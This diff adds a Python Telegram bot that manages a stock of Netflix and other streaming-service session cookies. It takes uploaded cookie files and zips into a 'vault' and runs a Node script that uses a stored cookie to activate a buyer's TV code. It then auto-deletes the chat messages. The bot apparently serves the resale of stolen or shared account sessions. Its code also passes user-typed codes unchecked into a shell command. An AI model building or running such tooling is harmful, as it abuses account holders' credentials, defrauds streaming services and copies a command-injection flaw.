+            f"• Stock disponible: <b>{len(fichas)}</b>\n"
+            f"• Plano: <b>{tel['plan']}</b>\n"
+            f"• País / Região: <b>{tel['pais']}</b>\n"
+            f"• Qualidade: <b>{tel['calidad']}</b>\n"
+            f"• Telas / Perfis: <b>{tel['pantallas']}</b>\n"
+            f"• Integridade: <b>{tel['integridad']}</b>"
+        )
+        tk_tel = InlineKeyboardMarkup([
+            [InlineKeyboardButton("⬅️ Volver a Netflix Central", callback_data="panel_netflix")],
+            [InlineKeyboardButton("⚡ Terminal Principal", callback_data="menu")]
+        ])
+        return await q.edit_message_text(txt_tel, reply_markup=tk_tel, parse_mode="HTML")
+
+    if data == "btn_netflix":
+        return await iniciar_flujo_tv(update, "netflix")
+
+async def manejar_documento(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not bot_activo or not update.message or not update.message.document: return
+    u = update.effective_user
+    doc = update.message.document
+    nombre_archivo = (doc.file_name or "").lower()
+    plat = esperando_checker.get(u.id) or next((c for c in NOMBRES_DISPLAY if c in nombre_archivo), "netflix")
+
+    if not (nombre_archivo.endswith(".txt") or nombre_archivo.endswith(".cookie") or nombre_archivo.endswith(".zip")):
+        return await update.message.reply_text("⚠️ Envía un archivo <b>.txt</b>, <b>.cookie</b> o <b>.zip</b>.", parse_mode="HTML")
+
+    msg_espera = await update.message.reply_text(f"🔍 Leyendo <code>{doc.file_name}</code> en Checker...", parse_mode="HTML")
+    contenido_bytes = await (await doc.get_file()).download_as_bytearray()
+    bloques = []
+    if nombre_archivo.endswith(".zip"):
+        try:
+            with zipfile.ZipFile(io.BytesIO(contenido_bytes)) as zf:
+                for info in zf.infolist():
+                    if not info.is_dir() and (info.filename.lower().endswith(".txt") or info.filename.lower().endswith(".cookie")):
+                        bloques.extend(parsear_bloques_txt(zf.read(info.filename).decode("utf-8", errors="ignore")))
+        except Exception as e: return await msg_espera.edit_text(f"❌ Error al leer ZIP: <code>{e}</code>", parse_mode="HTML")
+    else: bloques = parsear_bloques_txt(bytes(contenido_bytes).decode("utf-8", errors="ignore"))
+
+    agregados = guardar_en_cofre(plat, bloques)
+    esperando_checker.pop(u.id, None)
+    imprimir_panel_termux()
+    kb = InlineKeyboardMarkup([[InlineKeyboardButton("⚡ Terminal Principal", callback_data="menu")]])
+    await msg_espera.edit_text(f"✅ <b>Checker Completado (TXT)</b>\n\n📄 Archivo: <code>{doc.file_name}</code>\n🎯 Plataforma: <b>{plat.upper()}</b>\n📦 Registros cargados: <b>{agregados}</b>", reply_markup=kb, parse_mode="HTML")
+
+async def ejecutar_activacion(plat, cod, cookie):
+    try:
+        with open("cookie_temp.txt", "w", encoding="utf-8") as f: f.write(cookie)
+        proc = await asyncio.create_subprocess_shell(f"node automotizador.js {plat} {cod}", stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.PIPE)
+        stdout, stderr = await proc.communicate()
+        out = stdout.decode(errors="ignore").strip()
+        err = stderr.decode(errors="ignore").strip()
+        if out: print("[NODE OUT]:", out)
+        if err: print("[NODE ERR]:", err)
+        return "SUCCESS" in out
+    except Exception: return False
+
+async def _limpiar_chat(context, chat_id, msg_ids, segs=15):
+    await asyncio.sleep(segs)
+    for mid in msg_ids:
+        if not mid:
+            continue
+        try:
+            await context.bot.delete_message(chat_id=chat_id, message_id=mid)
+        except Exception:
+            pass
+
+async def proc_cod(update, context):
+    if not bot_activo or update.effective_user.id not in esperando_codigo: return
+    u = update.effective_user
+    p, f_txt = esperando_codigo[u.id]["plataforma"], esperando_codigo[u.id]["ficha"]
+    t = update.message.text.strip()
+    for pref in ("/tv ", "/pv ", "/hb ", "/cr ", "/pa "):
+        if t.lower().startswith(pref):
+            t = t[len(pref):].strip()
+            break
+    if es_codigo_falso(t, p):
+        return await update.message.reply_text("❌ <b>Código inválido o incorrecto.</b>\nVerifique y envíe nuevamente.", parse_mode="HTML")
+    m_p = await update.message.reply_text(f"🔄 Conectando a <b>{p.upper()} TV</b>...", parse_mode="HTML")
+    if await ejecutar_activacion(p, t, f_txt):
+        esperando_codigo.pop(u.id)
+        activaciones_hoy[u.id] = activaciones_hoy.get(u.id, 0) + 1
+        tk = InlineKeyboardMarkup([[InlineKeyboardButton("⚡ Terminal Principal", callback_data="menu")]])
+        await m_p.edit_text(f"🎉 <b>¡ACTIVACIÓN TV EXITOSA ({p.upper()})!</b>\nCódigo: <code>{t}</code>", reply_markup=tk, parse_mode="HTML")
+        asyncio.create_task(_limpiar_chat(context, update.effective_chat.id, [m_p.message_id, update.message.message_id], 15))
+    else:
+        esperando_codigo.pop(u.id)
+        devolver_ficha(p, f_txt)
+        tk = InlineKeyboardMarkup([[InlineKeyboardButton("⚡ Terminal Principal", callback_data="menu")]])
+        await m_p.edit_text(f"❌ <b>Falló la activación en {p.upper()} TV.</b> El código expiró o es inválido.", reply_markup=tk, parse_mode="HTML")
+        asyncio.create_task(_limpiar_chat(context, update.effective_chat.id, [m_p.message_id, update.message.message_id], 10))
+
+def main():
+    req = HTTPXRequest(connection_pool_size=8, connect_timeout=30.0, read_timeout=30.0)
+    app = ApplicationBuilder().token(TOKEN).request(req).post_init(post_init).build()
+    app.add_handler(CommandHandler("start", start))
+    app.add_handler(CallbackQueryHandler(manejar_botones))
+    registrar_modulo_paramount(app)
+    for cmd in ("tv", "pv", "hb", "cr", "pa"):
+        app.add_handler(CommandHandler(cmd, proc_cod))
+    app.add_handler(MessageHandler(filters.Document.ALL, manejar_documento))
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, proc_cod))
+    async def _ignorar_red(update, context):
+        from telegram.error import NetworkError, TimedOut
+        if isinstance(context.error, (NetworkError, TimedOut)):
+            return
+        print(f"[!] Error: {context.error}")
+
+    app.add_error_handler(_ignorar_red)
+    app.run_polling(bootstrap_retries=-1, drop_pending_updates=True)
+
+if __name__ == "__main__": main()
